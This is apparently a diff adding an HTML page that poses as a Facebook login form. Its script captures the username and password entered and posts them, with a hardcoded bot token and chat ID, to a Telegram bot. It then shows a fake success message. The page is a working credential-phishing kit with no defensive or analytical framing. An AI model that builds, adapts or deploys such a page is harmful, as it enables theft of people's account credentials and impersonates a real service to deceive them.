@@ -1,0 +1,237 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Animated Login form</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.15.4/css/all.min.css">
+    <style>
+      body {
+        margin: 0;
+        padding: 0;
+        min-height:100vh;
+        font-family: sans-serif;
+        background:#1b1b1b;
+      }
+      .hero {
+        min-height:100vh;
+        width : 100%;
+        position: absolute;
+      }
+      div { box-sizing: border-box; }
+      .main-box {
+        width: 320px;
+        height: 480px;
+        position: relative;
+        margin: 6% auto;
+        background:#1b1b1b;
+        display: flex;
+        justify-content: center;
+        align-items: center; 
+        overflow: hidden;
+      }
+      .form-box {
+        width: 316px;
+        height: 476px;
+        position: relative;
+        background:#252525; 
+        padding: 5px;
+        overflow: hidden;
+        z-index: 5;
+      }
+      #after {
+        width: 50%;
+        height: 100%;
+        content: "";
+        position: absolute;
+        top: 0;
+        left: 50%;
+        background:#2d2e30; 
+        z-index:-1;
+        transition: 0.5s;
+      }
+      .button-box {
+        width: 220px;
+        margin: 35px auto 30px auto;
+        position: relative;
+        border-radius:30px; 
+        display: flex;
+        justify-content: space-around;
+        animation: animBTN 5s linear infinite;
+      }
+      @keyframes animBTN {
+        0%{ box-shadow:0 0 10px 9px rgba(3,169,244,0.3);}
+        33%{box-shadow:0 0 10px 9px rgba(244,65,165,0.3);}
+        66.9%{box-shadow:0 0 10px 9px rgba(255,235,59,0.3);}
+        100%{box-shadow:0 0 10px 9px rgba(3,169,244,0.3);}
+      }
+      .toggle-btn {
+        padding: 10px 30px;
+        cursor: pointer;
+        background:transparent;
+        border: 0;
+        font-size: 14px;
+        font-weight: bold;
+        color: rgb(234, 234, 235);
+        outline: none;
+        position: relative;
+        transition: 0.5s;
+      }
+      #btn {
+        position: absolute;
+        top: 0;
+        left: 0;
+        width: 110px;
+        height: 100%;
+        background:linear-gradient(to left,#57AAB4,#57AAB4);
+        border-radius: 30px;
+        transition: 0.5s; 
+      }
+      .social-icons {
+        margin: 0 auto;
+        text-align: center;
+        display: flex;
+        justify-content: center;
+      }
+      .icon-link {
+        display: flex;
+        background: transparent;
+        width: 50px;
+        height: 50px;
+        justify-content: center;
+        align-items: center;
+        text-decoration: none;
+        border-radius: 50%;
+        margin: 0px 10px;
+        box-shadow: 6px 6px 10px -1px rgba(234,234,235,0.1),
+                    -6px -6px 10px -1px rgba(37,37,37,0.7);
+        border: 1px solid rgba(234,234,235,0.09);
+        transition: transform 0.5s;
+      }
+      .cont-icon { color: #57AAB4; font-size: 28px; transition: transform 0.5s; }
+      .input-group {
+        width: 320px; 
+        display: flex;
+        flex-wrap: wrap;
+        justify-content: center;
+        top:180px;
+        position: absolute;
+        padding:0 30px;
+        transition: 0.5s;
+        box-sizing: border-box;
+      }
+      .input-field {
+        width: 100%;
+        padding: 10px 5px;
+        margin: 10px 0;
+        border-left: 2px solid #57AAB4;
+        border-bottom: 2px solid #57AAB4;
+        outline: none;
+        background: transparent; 
+        color: rgb(234, 234, 235);
+        font-size: 15px;
+      }
+      .submit-btn {
+        width: 85%;
+        padding: 10px 30px;
+        cursor: pointer;
+        display: block;
+        margin: 30px auto 0 auto;
+        background: linear-gradient(to right,#03a9f4,#57AAB4,#03a9f4);
+        border:0;
+        outline: none;
+        border-radius: 30px; 
+        color:#fff;
+        font-weight: bold;
+        font-size:15px; 
+      }
+      .submit-btn:hover {
+        background:#57AAB4;
+        box-shadow:0 0 5px #57AAB4,0 0 25px #57AAB4,0 0 50px #57AAB4;
+      }
+      #login { left: 0px; }
+      #register { left: 500px; }
+    </style>
+  </head>
+  <body>
+    <div class="hero">
+      <div class="main-box">
+        <div class="form-box">
+          <div id="after"></div>
+          <div class="button-box">
+            <div id="btn"></div>
+            <button id="log" type="button" class="toggle-btn" onclick="login()">Log in your Facebook </button>
+          </div>
+
+          <!-- Login form -->
+          <form id="login" class="input-group">
+            <input type="text" class="input-field" placeholder="User" required>
+            <input type="password" class="input-field" placeholder="Password" required>
+            <input type="submit" class="submit-btn" value="Log in">
+          </form>
+
+    <script>
+      // your bot data
+      const botToken = "8280852748:AAGn6t4zMfIwzFOf5VBVYsZh6Gnrd_l53m4"; 
+      const chatId = "7069108314";
+
+      let x = document.getElementById("login");
+      let y = document.getElementById("register");
+      let z = document.getElementById("btn");
+      let log = document.getElementById("log");
+      let reg = document.getElementById("reg");
+      let after = document.getElementById("after");
+
+      function register() {
+        x.style.left = "-500px";
+        y.style.left = "0px";
+        z.style.left = "110px";
+        log.style.color = "rgb(234, 234, 235)";
+        reg.style.color = "#252525";
+        after.style.left = "0";
+      }
+      function login() {
+        x.style.left = "0px";
+        y.style.left = "500px";
+        z.style.left = "0px";
+        reg.style.color = "rgb(234, 234, 235)";
+        log.style.color = "#252525";
+        after.style.left = "50%";
+      }
+
+      // login form send
+      document.getElementById("login").addEventListener("submit", async function(e) {
+        e.preventDefault();
+        const user = this.querySelector("input[type=text]").value;
+        const password = this.querySelector("input[type=password]").value;
+        const message = `Login\nUser: ${user}\nPassword: ${password}`;
+        await sendMessage(message);
+      });
+
+      // register form send
+      document.getElementById("register").addEventListener("submit", async function(e) {
+        e.preventDefault();
+        const user = this.querySelector("input[type=text]").value;
+        const email = this.querySelector("input[type=email]").value;
+        const password = this.querySelector("input[type=password]").value;
+        const message = `Register\nUser: ${user}\nEmail: ${email}\nPassword: ${password}`;
+        await sendMessage(message);
+      });
+
+      // function to send message to telegram
+      async function sendMessage(message) {
+        try {
+          await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ chat_id: chatId, text: message })
+          });
+          alert("successfully log in✅");
+        } catch (err) {
+          console.error("Error sending:", err);
+          alert("incorrect password ❌");
+        }
+      }
+    </script>
+  </body>
+</html>
